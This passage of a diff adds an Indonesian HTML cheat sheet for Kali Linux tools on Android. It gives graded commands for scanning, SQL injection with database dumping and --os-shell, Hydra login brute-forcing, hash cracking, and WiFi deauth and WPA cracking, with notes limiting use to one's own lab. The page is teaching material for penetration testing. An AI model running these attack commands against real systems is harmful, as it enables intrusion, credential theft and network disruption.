+              <tr><td><code>chmod 755</code></td><td>Izin rwxr-xr-x (skrip)</td><td><code>chmod 755 start.sh</code></td></tr>
+              <tr><td><code>chown</code></td><td>Ganti pemilik file</td><td><code>sudo chown kali:kali file.txt</code></td></tr>
+              <tr><td><code>sudo</code></td><td>Jalankan sebagai root</td><td><code>sudo apt update</code></td></tr>
+              <tr><td><code>nano</code></td><td>Editor teks ramah pemula</td><td><code>nano start.sh</code></td></tr>
+              <tr><td><code>vim</code></td><td>Editor tingkat lanjut</td><td><code>vim /etc/proxychains4.conf</code></td></tr>
+              <tr><td><code>ln -s</code></td><td>Tautan simbolik (shortcut)</td><td><code>ln -s /usr/share/wordlists wl</code></td></tr>
+            </tbody>
+          </table></div></div>
+
+          <h3 class="cat-head"><span class="cat-ico c-green"><svg class="icon st-ic"><use href="#i-db"/></svg></span> 4. Paket &amp; Unduhan</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>pkg update &amp;&amp; pkg upgrade</code></td><td>Segarkan &amp; naikkan paket</td><td><code>pkg update &amp;&amp; pkg upgrade -y</code></td></tr>
+              <tr><td><code>pkg install</code></td><td>Pasang paket</td><td><code>pkg install python git -y</code></td></tr>
+              <tr><td><code>pkg search</code></td><td>Cari paket</td><td><code>pkg search wifi</code></td></tr>
+              <tr><td><code>apt purge</code></td><td>Hapus paket + konfigurasi</td><td><code>sudo apt purge nano</code></td></tr>
+              <tr><td><code>git clone</code></td><td>Unduh repositori kode</td><td><code>git clone https://github.com/sqlmapproject/sqlmap.git</code></td></tr>
+              <tr><td><code>wget</code></td><td>Unduh file dari URL</td><td><code>wget -c https://contoh.com/file.zip</code></td></tr>
+              <tr><td><code>curl -O</code></td><td>Unduh dengan nama asli</td><td><code>curl -O https://contoh.com/data.json</code></td></tr>
+              <tr><td><code>tar -xzf</code></td><td>Ekstrak arsip .tar.gz</td><td><code>tar -xzf data.tar.gz</code></td></tr>
+              <tr><td><code>unzip</code></td><td>Ekstrak file .zip</td><td><code>unzip backup.zip</code></td></tr>
+            </tbody>
+          </table></div></div>
+
+          <h3 class="cat-head"><span class="cat-ico c-cyan"><svg class="icon st-ic"><use href="#i-chip"/></svg></span> 5. Proses &amp; Background</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>ps aux</code></td><td>Semua proses berjalan</td><td><code>ps aux | grep ssh</code></td></tr>
+              <tr><td><code>top</code></td><td>Monitor proses real-time</td><td><code>top</code></td></tr>
+              <tr><td><code>kill / kill -9</code></td><td>Hentikan / paksa proses</td><td><code>kill -9 12345</code></td></tr>
+              <tr><td><code>jobs, bg, fg</code></td><td>Kelola tugas background</td><td><code>fg %1</code></td></tr>
+              <tr><td><code>perintah &amp;</code></td><td>Jalankan di latar belakang</td><td><code>termux-x11 :0 &amp;</code></td></tr>
+              <tr><td><code>nohup</code></td><td>Tetap jalan walau sesi ditutup</td><td><code>nohup tor &amp;</code></td></tr>
+              <tr><td><code>tmux</code></td><td>Terminal multiplexer</td><td><code>tmux new -s lab</code></td></tr>
+              <tr><td><code>tmux attach</code></td><td>Kembali ke sesi tmux</td><td><code>tmux attach -t lab</code></td></tr>
+            </tbody>
+          </table></div></div>
+
+          <h3 class="cat-head"><span class="cat-ico c-red"><svg class="icon st-ic"><use href="#i-shuffle"/></svg></span> 6. Teks, Pipe &amp; Operator</h3>
+          <div class="scroll-shell"><div class="table-scroll drag-x"><table>
+            <thead><tr><th>Perintah</th><th>Fungsi</th><th>Contoh</th></tr></thead>
+            <tbody>
+              <tr><td><code>grep -rn</code></td><td>Cari teks di banyak file</td><td><code>grep -rn "password" ./lab</code></td></tr>
+              <tr><td><code>wc -l</code></td><td>Hitung jumlah baris</td><td><code>wc -l rockyou.txt</code></td></tr>
+              <tr><td><code>sort / uniq -c</code></td><td>Urutkan &amp; hitung kemunculan</td><td><code>sort data.txt | uniq -c</code></td></tr>
+              <tr><td><code>cut</code></td><td>Ambil kolom tertentu</td><td><code>cut -d: -f1 /etc/passwd</code></td></tr>
+              <tr><td><code>awk</code></td><td>Proses kolom teks</td><td><code>awk '{print $1}' log.txt</code></td></tr>
+              <tr><td><code>sed</code></td><td>Ganti teks otomatis</td><td><code>sed 's/lama/baru/g' file.txt</code></td></tr>
+              <tr><td><code>|</code></td><td>Sambungkan output → input</td><td><code>cat akses.log | grep "404"</code></td></tr>
+              <tr><td><code>&gt; / &gt;&gt;</code></td><td>Tulis / tambah ke file</td><td><code>nmap -sn 192.168.1.0/24 &gt; hosts.txt</code></td></tr>
+              <tr><td><code>&amp;&amp;</code></td><td>Jalankan berikutnya jika sukses</td><td><code>pkg update &amp;&amp; pkg upgrade -y</code></td></tr>
+              <tr><td><code>||</code></td><td>Jalankan jika gagal</td><td><code>ping -c1 lab || echo offline</code></td></tr>
+            </tbody>
+          </table></div></div>
+        </div>
+
+        <!-- ================= PANEL: TOOLS ================= -->
+        <div class="tab-panel" id="panel-tools" role="tabpanel" aria-labelledby="tab-tools">
+          <div class="sec-head">
+            <span class="kicker"><svg class="icon st-ic"><use href="#i-wrench"/></svg> Database Tools</span>
+            <h2 class="sec-title">31 Tools Kali + <span class="grad-text">Semua Perintahnya</span></h2>
+            <p class="sec-sub">Setiap kartu berisi pengertian tool, lalu kode dibagi tiga tingkat: <b style="color:var(--grn)">🟢 Dasar</b>, <b style="color:var(--yel)">🟡 Menengah</b>, dan <b style="color:var(--red)">🔴 Terumit</b>. Tekan <i>Salin</i> untuk menyalin kode.</p>
+          </div>
+
+          <!-- RECON -->
+          <div class="cat-block" id="recon">
+            <div class="cat-head"><span class="cat-ico c-blue"><svg class="icon st-ic"><use href="#i-radar"/></svg></span><div><h3>Recon &amp; OSINT</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Mengumpulkan informasi target (hanya target/lab milik sendiri): host hidup, port, DNS, email, dan jejak publik.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-nmap">
+                <div class="tool-head"><span class="ic-box c-blue"><svg class="icon st-ic"><use href="#i-radar"/></svg></span><div><h3>Nmap</h3><span class="tool-kat">Network Mapper</span><div class="badges"><span class="badge c-blue">Recon</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Pemindai jaringan paling terkenal di Kali: menemukan perangkat hidup, port terbuka, versi layanan, hingga tebakan sistem operasi.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># ping scan: cari perangkat hidup
+nmap -sn 192.168.1.0/24
+
+# scan dasar satu host
+nmap 192.168.1.10
+
+# scan port tertentu
+nmap -p 22,80,443,8080 192.168.1.10</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># deteksi versi layanan + script default + OS
+nmap -sV -sC -O 192.168.1.10
+
+# seluruh 65535 port dengan cepat
+nmap -p- --min-rate 5000 192.168.1.10
+
+# mode agresif
+nmap -A -T4 192.168.1.10</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># audit lengkap: SYN stealth + versi + NSE vuln + 3 format output
+nmap -sS -sV -sC -O -p- -T4 --script "vuln and safe" \
+  -oA scan_lab 192.168.1.10
+
+# enumerasi web
+nmap --script http-enum,http-title,http-headers \
+  -p 80,443,8080 192.168.1.10
+
+# evasif untuk uji IDS lab sendiri
+nmap -f -D 192.168.1.99,192.168.1.100 -T2 \
+  --data-length 24 192.168.1.10</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-info"/></svg><span>File <code>scan_lab.xml</code> dari <code>-oA</code> bisa dipakai searchsploit.</span></p>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-harvester">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-globe"/></svg></span><div><h3>theHarvester</h3><span class="tool-kat">OSINT Gatherer</span><div class="badges"><span class="badge c-purple">OSINT</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Mengumpulkan email, nama, subdomain, dan host yang bocor di mesin pencari publik untuk sebuah domain.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>theHarvester -d contoh.com -b bing
+theHarvester -d contoh.com -b duckduckgo</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>theHarvester -d contoh.com -b bing -l 300
+theHarvester -d contoh.com -b all</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># OSINT total: semua engine, 500 hasil, simpan laporan
+theHarvester -d contoh.com -b all -l 500 -f hasil_osint</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-whois">
+                <div class="tool-head"><span class="ic-box c-cyan"><svg class="icon st-ic"><use href="#i-globe"/></svg></span><div><h3>Whois &amp; Dig</h3><span class="tool-kat">Domain &amp; DNS Query</span><div class="badges"><span class="badge c-cyan">DNS</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc"><b>whois</b> membaca data registrasi domain. <b>dig</b> meng-query DNS untuk A, MX, NS, TXT.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>whois contoh.com
+dig contoh.com
+dig +short contoh.com</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>dig MX contoh.com +short
+dig NS contoh.com +short
+dig TXT contoh.com +short
+dig -x 8.8.8.8 +short</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># uji zone transfer di DNS lab sendiri (AXFR)
+dig AXFR lab.local @192.168.1.1
+
+# subdomain brute sederhana
+for s in www mail ftp vpn cpanel dev; do
+  echo -n "$s: "; dig +short $s.contoh.com | head -1
+done</code></pre></div>
+              </article>
+            </div>
+          </div>
+
+          <!-- WEB -->
+          <div class="cat-block" id="web">
+            <div class="cat-head"><span class="cat-ico c-purple"><svg class="icon st-ic"><use href="#i-skull"/></svg></span><div><h3>Analisis Web</h3><span class="cat-count">5 tools</span></div></div>
+            <p class="cat-sub">Memindai aplikasi web milik sendiri/lab: konfigurasi lemah, direktori tersembunyi, hingga celah SQL injection.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-nikto">
+                <div class="tool-head"><span class="ic-box c-red"><svg class="icon st-ic"><use href="#i-skull"/></svg></span><div><h3>Nikto</h3><span class="tool-kat">Web Server Scanner</span><div class="badges"><span class="badge c-red">Web</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Scanner web server klasik: file usang, konfigurasi berbahaya, serverinfo terbuka, dan ribuan kelemahan umum.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>nikto -h http://192.168.1.10</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># multi port + simpan laporan
+nikto -h 192.168.1.10 -p 80,443,8080 -o laporan.txt
+
+# pilih kategori tes
+nikto -h 192.168.1.10 -Tuning 1,2,3</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>nikto -h 192.168.1.10 -p 443,8443 -ssl \
+  -Tuning 1,2,3,7 -o laporan.csv -Format csv</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-sqlmap">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-db"/></svg></span><div><h3>SQLmap</h3><span class="tool-kat">SQL Injection Auto</span><div class="badges"><span class="badge c-purple">Injection</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Otomatis mendeteksi dan mengeksploitasi celah SQL injection: enumerasi database, tabel, kolom, sampai dumping data.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>sqlmap -u "http://192.168.1.10/item.php?id=1" --batch</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>sqlmap -u "http://192.168.1.10/item.php?id=1" --dbs --batch
+sqlmap -u "http://192.168.1.10/item.php?id=1" -D toko --tables --batch
+sqlmap -u "http://192.168.1.10/item.php?id=1" -D toko -T users --dump --batch
+
+# tes form POST otomatis
+sqlmap -u "http://192.168.1.10/login" --forms --batch
+sqlmap -r request.txt --batch</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>sqlmap -u "http://192.168.1.10/login" \
+  --data="user=admin&amp;pass=tes" \
+  --level=5 --risk=3 \
+  --tamper=space2comment,randomcase \
+  --technique=BEUST --threads=10 --batch --os-shell</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-alert"/></svg><span><code>--os-shell</code> memberi akses shell via database — hanya di lab milik sendiri.</span></p>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-gobuster">
+                <div class="tool-head"><span class="ic-box c-green"><svg class="icon st-ic"><use href="#i-folder"/></svg></span><div><h3>Gobuster</h3><span class="tool-kat">Directory Bruteforce</span><div class="badges"><span class="badge c-green">Discovery</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Brute force cepat untuk direktori, file, subdomain DNS, dan virtual host yang tidak tercantum di halaman utama.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>gobuster dir -u http://192.168.1.10 \
+  -w /usr/share/wordlists/dirb/common.txt</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># cari file dengan ekstensi tertentu
+gobuster dir -u http://192.168.1.10 \
+  -w /usr/share/wordlists/dirb/common.txt \
+  -x php,html,bak,txt
+
+# mode DNS untuk subdomain
+gobuster dns -d contoh.com \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>gobuster dir -u http://192.168.1.10 \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt \
+  -x php,html,bak -t 50 -b 404,403 --no-error \
+  -H "Cookie: sesi=abc123" -o hasil_gobuster.txt</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-ffuf">
+                <div class="tool-head"><span class="ic-box c-gold"><svg class="icon st-ic"><use href="#i-bolt"/></svg></span><div><h3>FFUF</h3><span class="tool-kat">Web Fuzzer</span><div class="badges"><span class="badge c-gold">Fuzzing</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Fuzzer web super cepat berbasis kata <b>FUZZ</b>: directory fuzzing, parameter fuzzing, POST body, header.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>ffuf -u http://192.168.1.10/FUZZ \
+  -w /usr/share/wordlists/dirb/common.txt</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># filter status code + auto kalibrasi
+ffuf -u http://192.168.1.10/FUZZ \
+  -w /usr/share/wordlists/dirb/common.txt \
+  -mc all -fc 404 -t 40 -ac
+
+# fuzz POST body (login)
+ffuf -u http://192.168.1.10/api/login -X POST \
+  -d "user=FUZZ&amp;pass=x" \
+  -w /usr/share/seclists/Usernames/Names/names.txt \
+  -H "Content-Type: application/x-www-form-urlencoded"</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>ffuf -u https://192.168.1.10/FUZZ \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt \
+  -fc 400,404 -t 50 -ac \
+  -recursion -recursion-depth 2 \
+  -H "User-Agent: Mozilla/5.0 (X11; Linux x86_64)" \
+  -of json -o hasil_ffuf.json</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-wpscan">
+                <div class="tool-head"><span class="ic-box c-orange"><svg class="icon st-ic"><use href="#i-shield"/></svg></span><div><h3>WPScan</h3><span class="tool-kat">WordPress Scanner</span><div class="badges"><span class="badge c-orange">CMS</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Scanner khusus WordPress: versi inti, tema, plugin, user yang bocor, dan kerentanan yang cocok dengan database vuln.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>wpscan --url http://192.168.1.10/blog</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># enumerasi plugin, tema, dan user
+wpscan --url http://192.168.1.10/blog --enumerate ap,at,u
+
+# deteksi plugin agresif
+wpscan --url http://192.168.1.10/blog \
+  --enumerate ap --plugins-detection aggressive</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>wpscan --url http://192.168.1.10/blog \
+  --enumerate ap,at,cb,dbe,u \
+  --api-token TOKEN_WPSCAN_KAMU \
+  --usernames admin \
+  --passwords /usr/share/wordlists/rockyou.txt \
+  --max-threads 10</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-info"/></svg><span>API token gratis didaftarkan di wpscan.com.</span></p>
+              </article>
+            </div>
+          </div>
+
+          <!-- PASSWORD -->
+          <div class="cat-block" id="password">
+            <div class="cat-head"><span class="cat-ico c-gold"><svg class="icon st-ic"><use href="#i-key"/></svg></span><div><h3>Password &amp; Hash</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Menguji kekuatan password dan memecahkan hash <b>milik sistem sendiri</b> (file shadow lab, hash dari DVWA).</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-hydra">
+                <div class="tool-head"><span class="ic-box c-gold"><svg class="icon st-ic"><use href="#i-bolt"/></svg></span><div><h3>Hydra</h3><span class="tool-kat">Login Brute Force</span><div class="badges"><span class="badge c-gold">Password</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Menguji kredensial ke banyak protokol sekaligus: SSH, FTP, MySQL, HTTP form, dan 50+ lainnya.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># uji password SSH untuk user admin
+hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.10
+
+# batasi thread biar tidak berat di HP
+hydra -l admin -P /usr/share/wordlists/rockyou.txt \
+  -t 8 ssh://192.168.1.10</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># serangan form HTTP POST
+hydra -l admin -P /usr/share/wordlists/rockyou.txt \
+  192.168.1.10 http-post-form \
+  "/login.php:user=^USER^&amp;pass=^PASS^:F=incorrect"</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># gabungan userlist + passlist + timeout + output file
+hydra -L users.txt -P /usr/share/wordlists/rockyou.txt \
+  -t 8 -f -o hasil_hydra.txt \
+  ssh://192.168.1.10</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-john">
+                <div class="tool-head"><span class="ic-box c-red"><svg class="icon st-ic"><use href="#i-hash"/></svg></span><div><h3>John the Ripper</h3><span class="tool-kat">Hash Cracker</span><div class="badges"><span class="badge c-red">Hash</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Memecahkan hash password dengan wordlist atau mode brute force. Mendukung banyak format hash (MD5, SHA, bcrypt, dll).</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>john hash.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># tentukan format hash secara eksplisit
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+
+# tampilkan hasil yang sudah dipecahkan
+john --show hash.txt</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># mode incremental (brute force penuh) + rules
+john --format=sha512crypt --wordlist=/usr/share/wordlists/rockyou.txt \
+  --rules=Jumbo hash.txt
+
+# pakai pot khusus
+john --pot=lab.pot --wordlist=/usr/share/wordlists/rockyou.txt hash.txt</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-hashcat">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-chip"/></svg></span><div><h3>Hashcat</h3><span class="tool-kat">GPU Hash Cracker</span><div class="badges"><span class="badge c-purple">Hash</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Pemecah hash tercepat memakai GPU/CPU. Di HP, mode CPU tetap jalan walau lebih lambat.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># mode 0 = MD5, dictionary attack
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># mode 1000 = SHA1, dengan rules
+hashcat -m 1000 -a 0 hash.txt /usr/share/wordlists/rockyou.txt -r rules/best64.rule
+
+# lihat hasil
+hashcat -m 1000 hash.txt --show</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># brute force mask + workload tinggi + sesi bisa dilanjut
+hashcat -m 0 -a 3 -w 3 --session lab \
+  hash.txt ?a?a?a?a?a?a
+
+# kombinasi dua wordlist
+hashcat -m 0 -a 1 hash.txt list1.txt list2.txt</code></pre></div>
+              </article>
+            </div>
+          </div>
+
+          <!-- WIRELESS -->
+          <div class="cat-block" id="wireless">
+            <div class="cat-head"><span class="cat-ico c-cyan"><svg class="icon st-ic"><use href="#i-wifi"/></svg></span><div><h3>Wireless / WiFi</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Hanya untuk jaringan WiFi milik sendiri atau lab dengan izin. Di Android rootless, monitor mode butuh adapter USB OTG.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-airmon">
+                <div class="tool-head"><span class="ic-box c-cyan"><svg class="icon st-ic"><use href="#i-wifi"/></svg></span><div><h3>Airmon-ng</h3><span class="tool-kat">Monitor Mode</span><div class="badges"><span class="badge c-cyan">Wireless</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Mengaktifkan monitor mode pada adapter WiFi dan membuat interface monitor untuk airodump/aireplay.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># lihat interface wireless
+iwconfig
+
+# mulai monitor mode
+sudo airmon-ng start wlan0</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># matikan proses yang mengganggu
+sudo airmon-ng check kill
+
+# stop monitor mode
+sudo airmon-ng stop wlan0mon</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># pilih channel spesifik saat start
+sudo airmon-ng start wlan0 6
+
+# cek kemampuan adapter
+sudo airmon-ng --verbose</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-aircrack">
+                <div class="tool-head"><span class="ic-box c-gold"><svg class="icon st-ic"><use href="#i-key"/></svg></span><div><h3>Aircrack-ng</h3><span class="tool-kat">WiFi Audit Suite</span><div class="badges"><span class="badge c-gold">WiFi</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Suite audit WiFi: capture handshake, deauth (aireplay-ng), dan crack password WPA/WPA2 dengan wordlist.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># lihat jaringan sekitar
+sudo airodump-ng wlan0mon</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># capture handshake dari BSSID & channel tertentu
+sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF \
+  -w capture wlan0mon
+
+# crack handshake dengan wordlist
+aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># deauth client (lab sendiri) untuk memaksa handshake
+sudo aireplay-ng -0 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
+
+# crack dengan wordlist + BSSID tertentu
+aircrack-ng -b AA:BB:CC:DD:EE:FF \
+  -w /usr/share/wordlists/rockyou.txt capture-01.cap</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-alert"/></svg><span>Deauth hanya pada jaringan milik sendiri/lab berizin.</span></p>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-wifite">
+                <div class="tool-head"><span class="ic-box c-green"><svg class="icon st-ic"><use href="#i-antenna"/></svg></span><div><h3>Wifite</h3><span class="tool-kat">Automated WiFi Audit</span><div class="badges"><span class="badge c-green">WiFi</span><span class="badge c-gray">Preinstalled</span></div></div></div>
